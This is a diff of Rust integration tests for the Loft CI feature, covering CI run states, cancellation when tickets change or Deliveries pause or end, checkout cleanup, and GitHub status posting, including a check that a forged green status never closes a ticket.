+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "changes", "notes": "The total is off by one." })).await.unwrap();
+        let brief = woken(&st, &dev).last().unwrap().clone();
+        assert!(brief.contains("## QA (qa agent)\n\nThe total is off by one.\n\n## Loft CI\n\n"), "{brief}");
+        assert!(brief.contains(&format!("Loft CI failed on `{}`, the ticket's commit: `test`. Loft ran it again from scratch, with the build removed, and it failed again.", &sha[..7])), "{brief}");
+        assert!(brief.contains("The end of its log:\n\n```\ntest store::total ... FAILED\n```"), "{brief}");
+        assert_eq!(rounds_by(&delivery(&st, slug), 41), [vec!["qa".to_string(), "loft_ci".to_string()]]);
+        assert!(delivery(&st, slug).flaky.is_empty(), "nothing flaky");
+    }
+
+    // ---- The CI run on the Delivery's page (#713) ----
+
+    /// Ticket #41's row as the Delivery's page reads it.
+    fn ci_row(st: &AppState, slug: &str) -> Value {
+        crate::delivery::delivery_json(st, &delivery(st, slug))["tickets"][0].clone()
+    }
+
+    /// Whether the clients showing the Delivery of `slug` were told it moved since `events` last looked.
+    fn told(events: &mut tokio::sync::broadcast::Receiver<crate::state::Event>, slug: &str) -> bool {
+        std::iter::from_fn(|| events.try_recv().ok()).filter(|e| matches!(e, crate::state::Event::Delivery { repo, spec: 40 } if repo == slug)).count() > 0
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn each_tickets_row_shows_its_ci_run_live_queued_running_then_failed_and_opening_it_gives_each_commands_result_and_log() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-row", "octo/lci-row");
+        let (dev, _) = building(&st, &fake, name, &["qa"]).await;
+        let recipe = crate::loft_ci::tests::recipe(&[("deps", "true")], &[("wait", &gated(), "1m"), ("test", FAILS_ON_TICKET, "1m")]);
+        let repo = loft_ci_project(&st, &fake, name, &recipe).await;
+        assert_eq!(ci_row(&st, slug)["loft_ci_run"], Value::Null, "no CI run before the submit: no mark");
+
+        // Another CI run runs first, not a ticket's: the ticket's is queued, and says it waits for another one.
+        let base = crate::loft_ci::tests::sh(&repo.work, &["rev-parse", "main"]).trim().to_string();
+        let (before, _) = crate::loft_ci::request(&st, name, &base, None).await.unwrap();
+        runs_a_command(&st, &before.id).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        let row = ci_row(&st, slug);
+        let id = row["loft_ci"].as_str().unwrap().to_string();
+        let run = &row["loft_ci_run"];
+        assert_eq!((&run["id"], &run["state"], &run["sha"], &run["commit"], &run["reused"], &run["environment"]), (&json!(id), &json!("queued"), &json!(sha), &json!(sha), &json!(false), &json!(null)));
+        let open = async |id: &str| crate::loft_ci::get_route(axum::extract::State(st.clone()), axum::http::HeaderMap::new(), axum::extract::Path(id.to_string()), axum::extract::Query(Default::default())).await.unwrap().0["run"].clone();
+        let v = open(&id).await;
+        assert_eq!((&v["state"], &v["waits_for"]), (&json!("queued"), &json!(null)));
+        assert!(v["commands"].as_array().unwrap().iter().all(|c| c["state"] == "waiting"), "{v}");
+
+        // Running, live: each move of the CI run tells the clients showing the Delivery, with no other change to it.
+        let mut events = st.events.subscribe();
+        std::fs::write(crate::loft_ci::checkout_dir(&st, name).join("gate"), "").unwrap();
+        // Its gated check runs: the prepare command before it passed. (Its checkout was cleaned, the gate with it.)
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(90);
+        while crate::loft_ci::get(&st, &id).is_none_or(|r| r.commands[1].state != "running") {
+            assert!(std::time::Instant::now() < deadline, "the gated check never ran");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        let run = ci_row(&st, slug)["loft_ci_run"].clone();
+        assert_eq!(run["state"], "running");
+        assert!(run["started_at"].is_string(), "the mark's time runs from its start: {run}");
+        assert!(told(&mut events, slug), "the CI run starting told the Delivery's clients");
+        let v = open(&id).await;
+        assert_eq!(v["commands"][0]["state"], "passed", "{v}");
+        assert!(v["commands"][0]["duration_ms"].is_u64());
+
+        // Failed, after the retry from scratch: each command's result and duration, and the log of the one that failed.
+        std::fs::write(crate::loft_ci::checkout_dir(&st, name).join("gate"), "").unwrap();
+        open_gate_again(&st, slug, name, 41).await;
+        assert_eq!(ci_run_done(&st, &id).await.state, "failed");
+        assert!(told(&mut events, slug), "the CI run ending told the Delivery's clients");
+        let run = ci_row(&st, slug)["loft_ci_run"].clone();
+        assert_eq!((&run["state"], &run["environment"], &run["flaky"]), (&json!("failed"), &json!(null), &json!([])));
+        assert!(run["duration_ms"].is_u64() && run["ended_at"].is_string(), "{run}");
+        let v = open(&id).await;
+        let test = &v["commands"][2];
+        assert_eq!((&test["name"], &test["state"], &test["exit_code"]), (&json!("test"), &json!("failed"), &json!(1)));
+        assert!(test["duration_ms"].is_u64() && test["log"].as_str().unwrap().contains("boom-output"), "{test}");
+        assert!(v["first"].is_array(), "it ran twice: {v}");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_tickets_ci_run_reused_from_another_commit_with_the_same_content_says_so() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-reused", "octo/lci-reused");
+        let (dev, _) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])).await;
+        let first = delivered(&fake, slug, &repo, "store.rs");
+        let (green, _) = crate::loft_ci::request(&st, name, &first, None).await.unwrap();
+        assert_eq!(ci_run_done(&st, &green.id).await.state, "passed");
+
+        // The same content on another commit: the ticket's CI run is that green one, and its row says it was reused.
+        crate::loft_ci::tests::sh(&repo.work, &["commit", "-q", "--allow-empty", "-m", "Same code"]);
+        crate::loft_ci::tests::sh(&repo.work, &["push", "-q", "origin", "HEAD"]);
+        let second = crate::loft_ci::tests::sh(&repo.work, &["rev-parse", "HEAD"]).trim().to_string();
+        fake.route("GET", &format!("/repos/{slug}/compare/{second}...{CI_HEAD}"), 200, json!({ "status": "ahead" }));
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [second] })).await.unwrap();
+        let run = ci_row(&st, slug)["loft_ci_run"].clone();
+        assert_eq!((&run["id"], &run["state"], &run["sha"], &run["commit"], &run["reused"]), (&json!(green.id), &json!("passed"), &json!(first), &json!(second), &json!(true)));
+    }
+
+    // ---- Loft CI's queue and disk (#708) ----
+
+    /// CI run `id` once it left `queued` and `running`.
+    async fn ci_run_done(st: &AppState, id: &str) -> crate::loft_ci::CiRun {
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(90);
+        loop {
+            let run = crate::loft_ci::get(st, id).expect("a CI run recorded");
+            if !matches!(run.state.as_str(), "queued" | "running") {
+                return run;
+            }
+            assert!(std::time::Instant::now() < deadline, "the CI run never ended: {run:?}");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+    }
+
+    /// Waits until ticket `n`'s CI run runs its command.
+    async fn ci_running(st: &AppState, slug: &str, n: i64) -> String {
+        let id = delivery(st, slug).ticket(n).unwrap().loft_ci.clone();
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(90);
+        while crate::loft_ci::get(st, &id).is_none_or(|r| r.commands.iter().all(|c| c.state != "running")) {
+            assert!(std::time::Instant::now() < deadline, "the CI run never ran");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        id
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_change_round_cancels_the_ci_run_of_the_submit_before_and_the_fix_gets_its_own() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-resubmit", "octo/lci-resubmit");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        fake.route("POST", &format!("/repos/{slug}/issues/41/labels"), 200, json!([]));
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &gated(), "1m")])).await;
+        let first = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [first] })).await.unwrap();
+        let old = ci_running(&st, slug, 41).await;
+
+        // The QA asks for changes while the CI run still runs: the Dev fixes and submits again.
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "changes", "notes": "The total is off by one." })).await.unwrap();
+        let fix = delivered(&fake, slug, &repo, "fix.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [first, fix] })).await.unwrap();
+
+        // The run of the submit before is cancelled, with the process it ran, once the Change round made it moot (it
+        // doesn't hold the CI turn while the Dev fixes); the ticket waits for its new one.
+        let cancelled = ci_run_done(&st, &old).await;
+        assert_eq!((cancelled.state.as_str(), cancelled.error.as_deref(), cancelled.commands[0].state.as_str()), ("cancelled", Some("a Change round of #41 made it moot"), "cancelled"));
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_ne!(t.loft_ci, old);
+        assert_eq!((crate::loft_ci::get(&st, &t.loft_ci).unwrap().sha, t.verdicts.get("loft_ci").map(String::as_str)), (fix.clone(), Some("pending")));
+        // Its commit shows why on GitHub.
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while !loft_ci_statuses(&fake, slug, &first).iter().any(|(s, _)| s == "error") {
+            assert!(std::time::Instant::now() < deadline, "{:?}", loft_ci_statuses(&fake, slug, &first));
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        assert_eq!(loft_ci_statuses(&fake, slug, &first).last().unwrap(), &("error".to_string(), "Cancelled: a Change round of #41 made it moot".to_string()));
+
+        open_gate(&st, slug, name, 41).await;
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn pausing_a_delivery_cancels_its_ci_run_and_resume_asks_for_it_again() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-pause", "octo/lci-pause");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &gated(), "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        let old = ci_running(&st, slug, 41).await;
+
+        crate::delivery::pause(&st, slug, 40).await.unwrap();
+        let cancelled = ci_run_done(&st, &old).await;
+        assert_eq!((cancelled.state.as_str(), cancelled.error.as_deref()), ("cancelled", Some("its Delivery was paused")));
+        // Paused, nothing asks for it again.
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(delivery(&st, slug).ticket(41).unwrap().loft_ci, old);
+
+        // Resumed, Loft asks for the CI run again, on the same commit, and the ticket closes once it is green.
+        crate::delivery::resume(&st, slug, 40).await.unwrap();
+        crate::delivery::follow_all(&st).await;
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_ne!(t.loft_ci, old, "a new CI run");
+        assert_eq!(crate::loft_ci::get(&st, &t.loft_ci).unwrap().sha, sha);
+        assert_eq!(delivery(&st, slug).state, "running", "a cancelled run is no stall");
+        open_gate(&st, slug, name, 41).await;
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_loft_ci_checkout_stays_through_a_delivery_and_goes_when_the_projects_last_one_ends() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-disk", "octo/lci-disk");
+        let (dev, _team) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &gated(), "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        let running = ci_running(&st, slug, 41).await;
+        let dir = crate::loft_ci::checkout_dir(&st, name);
+        // Another Delivery of the same project, under way too.
+        let mut other = delivery(&st, slug);
+        (other.spec, other.tickets) = (60, vec![]);
+        st.db.save_delivery(&other).unwrap();
+
+        // Clean all lists the checkout with its size, unticked while a Delivery of its project is under way and locked
+        // while a CI run uses it; the daily Sweep leaves it.
+        let listed = |st: &AppState| {
+            let st = st.clone();
+            async move {
+                let q: crate::sweep::PreviewOpts = serde_json::from_value(json!({})).unwrap();
+                let axum::Json(l) = crate::sweep::preview(axum::extract::State(st), axum::extract::Query(q)).await;
+                l.items.into_iter().find(|i| i.kind == "loft_ci")
+            }
+        };
+        let item = listed(&st).await.expect("the checkout is listed");
+        assert_eq!((item.path.as_path(), item.name.as_str(), item.agent.as_str(), item.category), (dir.as_path(), "Loft CI checkout of lci-disk", "", "loft_ci"));
+        assert!(item.bytes > 0, "{item:?}");
+        assert_eq!((item.blocked.as_str(), item.ticked), ("a CI run is using it", false));
+        crate::sweep::run(&st, Some(crate::sweep::DAILY), None, None).await;
+        assert!(dir.join(".git").is_dir(), "the Sweep never removes it during a Delivery");
+        open_gate(&st, slug, name, 41).await;
+        assert_eq!(ci_run_done(&st, &running).await.state, "passed");
+        let item = listed(&st).await.unwrap();
+        assert_eq!((item.blocked.as_str(), item.label.as_str(), item.ticked), ("", "Delivery of lci-disk under way", false));
+        let log = crate::sweep::run(&st, Some(crate::sweep::DAILY), None, None).await;
+        assert!(dir.join(".git").is_dir(), "the Sweep never removes it during a Delivery");
+        assert!(log.skipped.iter().any(|s| s.rel.starts_with("loft-ci/checkouts/") && s.reason == "a Delivery of lci-disk is under way"), "{:?}", log.skipped);
+
+        // One Delivery ends: the other still runs, so the checkout stays.
+        crate::delivery::update(&st, slug, 40, |d| d.state = "settled".into()).unwrap();
+        tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+        assert!(dir.exists(), "another Delivery of the project is under way");
+        // The project's last Delivery ends: its checkout goes.
+        crate::delivery::update(&st, slug, 60, |d| d.state = "settled".into()).unwrap();
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while dir.exists() {
+            assert!(std::time::Instant::now() < deadline, "the checkout stayed after the last Delivery ended");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        assert!(listed(&st).await.is_none(), "nothing left to list");
+        // Its CI run's record and logs stay.
+        assert_eq!(crate::loft_ci::get(&st, &running).unwrap().state, "passed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_delivery_that_ends_while_its_ci_run_runs_cancels_it_and_its_checkout_goes_once_it_stopped() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-end", "octo/lci-end");
+        let (dev, _team) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &gated(), "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        let running = ci_running(&st, slug, 41).await;
+        let dir = crate::loft_ci::checkout_dir(&st, name);
+
+        crate::delivery::update(&st, slug, 40, |d| d.state = "settled".into()).unwrap();
+        let run = ci_run_done(&st, &running).await;
+        assert_eq!((run.state.as_str(), run.error.as_deref()), ("cancelled", Some("its Delivery ended")));
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while dir.exists() {
+            assert!(std::time::Instant::now() < deadline, "the checkout stayed after its CI run stopped");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn the_loft_ci_checkout_stays_under_a_ci_run_that_runs_when_the_projects_last_delivery_ends_and_goes_after_it() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-busy", "octo/lci-busy");
+        let (dev, _team) = building(&st, &fake, name, &["qa"]).await;
+        // Only a commit with the file `slow` waits for the gate.
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &format!("[ ! -f slow ] || {}", gated()), "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        let dir = crate::loft_ci::checkout_dir(&st, name);
+
+        // A CI run of the project no Delivery asked for (as `POST /api/loft-ci/runs` asks one) runs its command.
+        let slow = repo.commit(&[("slow", "\n")], "Slow");
+        let (asked, _) = crate::loft_ci::request(&st, &delivery(&st, slug).project, &slow, None).await.unwrap();
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(90);
+        while crate::loft_ci::get(&st, &asked.id).is_none_or(|r| r.commands.iter().all(|c| c.state != "running")) {
+            assert!(std::time::Instant::now() < deadline, "the CI run never ran");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+
+        // The project's last Delivery ends: nothing cancels that run, and its checkout stays under it.
+        crate::delivery::update(&st, slug, 40, |d| d.state = "settled".into()).unwrap();
+        tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+        assert!(dir.join(".git").is_dir(), "the checkout went under a running CI run");
+        assert_eq!(crate::loft_ci::get(&st, &asked.id).unwrap().state, "running");
+
+        // The run ends: the checkout goes then.
+        std::fs::write(dir.join("gate"), "").unwrap();
+        assert_eq!(ci_run_done(&st, &asked.id).await.state, "passed");
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while dir.exists() {
+            assert!(std::time::Instant::now() < deadline, "the checkout stayed after the CI run ended");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_reviewers_commits_on_a_ticket_whose_ci_run_still_runs_cancel_it_and_the_ticket_waits_for_their_run() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-fix-run", "octo/lci-fix-run");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        fake.route("POST", &format!("/repos/{slug}/issues/41/labels"), 200, json!([]));
+        // Every CI run waits for the gate, opened only once the ticket was seen waiting for the QA's run: the Dev's run is
+        // cancelled before it opens, and the QA's can't end (and close the ticket) before that check.
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("wait", &gated(), "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        let old = ci_running(&st, slug, 41).await;
+
+        // The QA passes with a test of its own while the Dev's CI run still runs: that run is cancelled.
+        let mine = repo.commit(&[("qa_test.go", "passes\n")], "A test");
+        commit_files(&fake, slug, &mine, &["qa_test.go"]);
+        fake.route("GET", &format!("/repos/{slug}/compare/{mine}...{CI_HEAD}"), 200, json!({ "status": "ahead" }));
+        let qa = team[0].name.clone();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "Added a test.", "commits": [mine] })).await.unwrap();
+        let cancelled = ci_run_done(&st, &old).await;
+        assert_eq!((cancelled.state.as_str(), cancelled.error.as_deref()), ("cancelled", Some(format!("{qa}'s commits on #41 replaced it").as_str())));
+
+        // The ticket waits for the CI run of the QA's commits, and closes once it is green.
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_ne!(t.loft_ci, old, "a new CI run");
+        assert_eq!((crate::loft_ci::get(&st, &t.loft_ci).unwrap().sha, t.verdicts.get("loft_ci").map(String::as_str)), (mine.clone(), Some("pending")));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "review", "it waits for the new run");
+        open_gate(&st, slug, name, 41).await;
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_loft_ci_checkout_left_with_no_delivery_under_way_is_ticked_in_clean_and_the_daily_sweep_removes_it() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-left", "octo/lci-left");
+        let (dev, _team) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        let dir = crate::loft_ci::checkout_dir(&st, name);
+        // As a Loft that stopped before its Delivery ended leaves it: the Delivery is over, the checkout still there.
+        let mut d = delivery(&st, slug);
+        d.state = "settled".into();
+        st.db.save_delivery(&d).unwrap();
+        assert!(dir.join(".git").is_dir());
+
+        let q: crate::sweep::PreviewOpts = serde_json::from_value(json!({})).unwrap();
+        let axum::Json(l) = crate::sweep::preview(axum::extract::State(st.clone()), axum::extract::Query(q)).await;
+        let item = l.items.into_iter().find(|i| i.kind == "loft_ci").expect("listed");
+        assert_eq!((item.blocked.as_str(), item.label.as_str(), item.ticked), ("", "", true));
+        let log = crate::sweep::run(&st, Some(crate::sweep::DAILY), None, None).await;
+        assert!(!dir.exists(), "the daily Sweep removes it");
+        let line = log.lines.iter().find(|l| l.path == dir).expect("its line in the Sweep's log");
+        assert!(line.error.is_none() && line.bytes > 0 && line.rel.starts_with("loft-ci/checkouts/lci-left-"), "{line:?}");
+    }
+
+    // ---- The "Loft CI" status on GitHub (#707) ----
+
+    /// The "Loft CI" statuses Loft posted to commit `sha` of `slug`, as (state, description).
+    fn loft_ci_statuses(fake: &Fake, slug: &str, sha: &str) -> Vec<(String, String)> {
+        posts(fake, slug, &format!("statuses/{sha}")).iter().filter(|b| b["context"] == "Loft CI").map(|b| (b["state"].as_str().unwrap().to_string(), b["description"].as_str().unwrap().to_string())).collect()
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_green_loft_ci_status_someone_else_wrote_on_github_never_closes_a_ticket() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-forged", "octo/lci-forged");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        let recipe = crate::loft_ci::tests::recipe(&[], &[("test", &format!("{}\nexit 1", gated()), "1m")]);
+        let repo = loft_ci_project(&st, &fake, name, &recipe).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        fake.route("POST", &format!("/repos/{slug}/statuses/{sha}"), 201, json!({}));
+        // Someone (a person, an agent with a token) marks the commit and the branch head green as "Loft CI".
+        let forged = json!({ "state": "success", "statuses": [{ "context": "Loft CI", "state": "success", "description": "Passed" }] });
+        for at in [sha.as_str(), CI_HEAD] {
+            fake.route("GET", &format!("/repos/{slug}/commits/{at}/status"), 200, forged.clone());
+        }
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+
+        // Its CI run still runs: it waits for Loft CI.
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "review");
+        // Red in Loft's record, once more from scratch too: a Change round for the Dev, whatever GitHub's status says.
+        open_gate(&st, slug, name, 41).await;
+        open_gate_again(&st, slug, name, 41).await;
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "failed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "started", "back with the Dev");
+        assert_eq!(rounds_by(&delivery(&st, slug), 41), [vec!["loft_ci".to_string()]]);
+        assert!(woken(&st, &dev).last().unwrap().contains("Loft CI asked for changes on ticket #41"));
+        assert!(fake.seen(&format!("/repos/{slug}/commits/{sha}/status")).is_empty(), "Loft never reads the status back");
+        // Loft's own status says red.
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while loft_ci_statuses(&fake, slug, &sha).last().is_none_or(|(s, _)| s != "failure") {
+            assert!(std::time::Instant::now() < deadline, "{:?}", loft_ci_statuses(&fake, slug, &sha));
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        assert_eq!(loft_ci_statuses(&fake, slug, &sha).last().unwrap().1, "Failed: test");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_loft_ci_status_github_refuses_never_stops_the_delivery_and_is_tried_again() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-refused", "octo/lci-refused");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        let path = format!("/repos/{slug}/statuses/{sha}");
+        fake.route("POST", &path, 403, json!({ "message": "Resource not accessible by integration" }));
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        let run = ci_run_ended(&st, slug, 41).await;
+        assert_eq!(run.state, "passed");
+
+        // GitHub refuses the status: the ticket closes all the same, and the run keeps why.
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+        assert_eq!(delivery(&st, slug).state, "running");
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        let shown = loop {
+            let s = st.db.ci_statuses(Some(&run.id), "", "").unwrap().remove(0);
+            if s.error.starts_with("GitHub 403") && loft_ci_statuses(&fake, slug, &sha).iter().any(|(s, _)| s == "success") {
+                break s;
+            }
+            assert!(std::time::Instant::now() < deadline, "{s:?}");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        };
+        assert!(shown.posted.is_empty() && !shown.settled, "{shown:?}");
+
+        // GitHub takes it later: Loft's next try posts it.
+        fake.route("POST", &path, 201, json!({}));
+        crate::loft_ci::post_statuses(&st, None).await;
+        let s = st.db.ci_statuses(Some(&run.id), "", "").unwrap().remove(0);
+        assert!(s.posted.starts_with("success Passed in ") && s.error.is_empty() && s.settled, "{s:?}");
+    }
+
+    #[tokio::test]
+    async fn on_the_ready_pr_loft_cis_own_status_is_no_check_to_wait_for() {
+        let st = state();
+        let fake = own_fake(&st);
+        let slug = "octo/ready-lci-status";
+        ready_with_ci(&st, &fake, "ready-lci-status", json!([run("in_progress", None)])).await;
+        assert_eq!(delivery(&st, slug).final_ci, "following");
+
+        // GitHub's CI is green, and the "Loft CI" status on the head is still pending (or red): it's done.
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("completed", Some("success"))] }));
+        let statuses = json!({ "statuses": [{ "context": "Loft CI", "state": "pending", "description": "Running" }, { "context": "Loft CI", "state": "failure", "description": "Failed: test" }] });
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/status"), 200, statuses);
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert!(d.state == "ready" && d.final_ci.is_empty() && !d.done_at.is_empty(), "{d:?}");
+
+        // Another check's status still counts.
+        let st = state();
+        let fake = own_fake(&st);
+        ready_with_ci(&st, &fake, "ready-lci-status", json!([run("in_progress", None)])).await;
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("completed", Some("success"))] }));
+        let statuses = json!({ "statuses": [{ "context": "Loft CI", "state": "success" }, { "context": "ci/jenkins", "state": "pending" }] });
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/status"), 200, statuses);
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(delivery(&st, slug).final_ci, "following");
+    }
+
+    // ---- A Delivery with Loft CI spends no Actions minutes until its PR is ready (#782) ----
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn with_loft_ci_every_commit_the_delivery_pushes_ends_with_skip_checks_a_merge_of_the_base_too() {
+        use crate::skip_checks::tests::{branches, clones, commit_file, git, message};
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-mark", "octo/lci-mark");
+        // The project has its recipe when the Delivery starts: its branch is marked from then on.
+        let recipe = crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")]);
+        building_then(&st, &fake, name, &["qa"], vec![ticket("Store", &[]), ticket("API", &["Store"])], |st, _| {
+            loft_ci_repo(st, &fake, name, &recipe);
+        })
+        .await;
+        let deadline = std::time::Instant::now() + std::time::Duration::from_secs(30);
+        while branches(&st).is_empty() {
+            assert!(std::time::Instant::now() < deadline, "the branch never got listed as the Delivery started");
+            tokio::time::sleep(std::time::Duration::from_millis(20)).await;
+        }
+        assert_eq!(branches(&st), format!("{slug}\tspec/40-rounds\n"));
+
+        // The Dev's clone, with the hooks every agent's run gets, commits a ticket and merges the base, which moved on.
+        let env = crate::skip_checks::agent_env(&st);
+        let (work, base) = clones(name, "spec/40-rounds");
+        commit_file(&work, &env, "store.rs", "Store\n\nRefs #41");
+        commit_file(&base, &[], "base.rs", "Elsewhere on main");
+        git(&base, &[], &["push", "-q", "origin", "main"]).unwrap();
+        git(&work, &env, &["fetch", "-q", "origin"]).unwrap();
+        git(&work, &env, &["merge", "-q", "--no-edit", "origin/main"]).unwrap();
